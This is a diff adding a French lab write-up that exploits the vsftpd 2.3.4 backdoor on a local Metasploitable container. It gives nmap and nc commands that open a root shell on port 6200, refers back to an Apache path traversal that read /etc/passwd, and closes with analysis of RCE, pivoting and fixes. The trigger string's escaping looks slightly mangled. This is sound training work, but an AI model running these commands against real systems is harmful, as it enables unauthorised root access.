@@ -367,3 +367,44 @@ L'examen des journaux du conteneur permet d'identifier précisément la chronolo
    * **Interprétation :** Cette ligne confirme l'exploitation. L'attaquant a utilisé des points encodés (`.%2E/`). Le serveur a décodé la requête, a laissé remonter l'arborescence jusqu'au fichier système, et a renvoyé un code HTTP **200 OK** avec un contenu de 962 octets (le fichier `/etc/passwd`).
 
 *Note pour le défenseur :* Même si l'attaquant a encodé les points en minuscules (`%2e`), le serveur enregistre la trace dans ses logs en majuscules (`.%2E/`). C'est un excellent indicateur de compromission (IoC) à surveiller pour détecter des tentatives d'exploitation de cette faille.
+
+## Mission 4 — Extension : d'un vieux service à un shell
+
+#### Commandes d'exploitation exécutées :
+```bash
+# Lancement de l'environnement metasploitable
+docker-compose -f metasploitable/docker-compose.yml up -d
+
+# Récupération de l'adresse IP exacte du conteneur acme-ms2
+MS=\$(docker inspect -f '{{range .NetworkSettings.Networks}}{{.IPAddress}}{{end}}' acme-ms2)
+
+# Scan de reconnaissance de la version du service FTP
+nmap -sV -p21 "\$MS"
+
+# Envoi de la chaîne malveillante pour déclencher la porte dérobée (Backdoor)
+printf 'USER x:\()\r\nPASS x\r\\)n' | nc -w 3 "\$MS" 21
+
+# Connexion immédiate au shell root sur le port interactif secret 6200
+printf 'id; uname -n; exit\n' | nc -w 3 "\$MS" 6200
+```
+
+#### Preuves (Captures d'écran) :
+
+<img width="793" height="847" alt="23" src="https://github.com/user-attachments/assets/8d4da0f9-b029-4732-b112-5222976efcfb" />
+
+<img width="795" height="847" alt="24" src="https://github.com/user-attachments/assets/cd248a0f-0d30-463f-806a-658692924543" />
+
+#### Réponses aux questions d'analyse
+
+1. **Quelle est la différence fondamentale entre ce shell et la lecture de fichier de la Mission 3 ?**
+   * **Dans la Mission 3 (Path Traversal Apache) :** Nous avions uniquement un accès restrictif en **lecture seule** sur le système de fichiers. Nous étions spectateurs et ne pouvions pas forcer la machine à exécuter des commandes ou des scripts applicatifs.
+   * **Dans la Mission 4 (Backdoor FTP) :** L'obtention d'un **shell** nous offre une capacité d'**Exécution de Code Arbitraire (RCE)** complète et interactive. L'identifiant renvoyé `uid=0(root)` démontre que nous contrôlons la machine avec les privilèges maximaux (super-utilisateur). Nous pouvons donner des ordres au système (modifier des fichiers, ajouter des processus, installer des outils) au lieu de simplement lire des données.
+
+2. **Qu'est-ce que ce nouvel accès permettrait à un attaquant de faire ?**
+   Avec un accès `root` interactif sur ce conteneur, un attaquant dispose d'un contrôle total et peut :
+   * S'en servir comme point d'appui pour réaliser du **pivotement réseau** (Lateral Movement) afin de cartographier et attaquer d'autres sous-réseaux internes de l'entreprise ACME normalement inaccessibles.
+   * Installer des logiciels malveillants persistants, effacer les logs d'audit pour masquer ses traces, ou exfiltrer l'intégralité des données confidentielles du serveur.
+
+3. **Quelle protection empêcherait précisément cette exploitation ?**
+   * **Correction logicielle :** Remplacer immédiatement cette version compromise et altérée de `vsftpd 2.3.4` par un binaire sain, vérifié et mis à jour, provenant des canaux de distribution officiels.
+   * **Défense en profondeur (Réseau) :** Mettre en place un pare-feu (Firewall) ou une politique d'isolement réseau stricte (Network Policies Docker) pour interdire tout flux entrant ou sortant sur des ports non explicitement autorisés (comme le port non standard `6200`), neutralisant l'accès au shell même si la backdoor venait à être déclenchée.
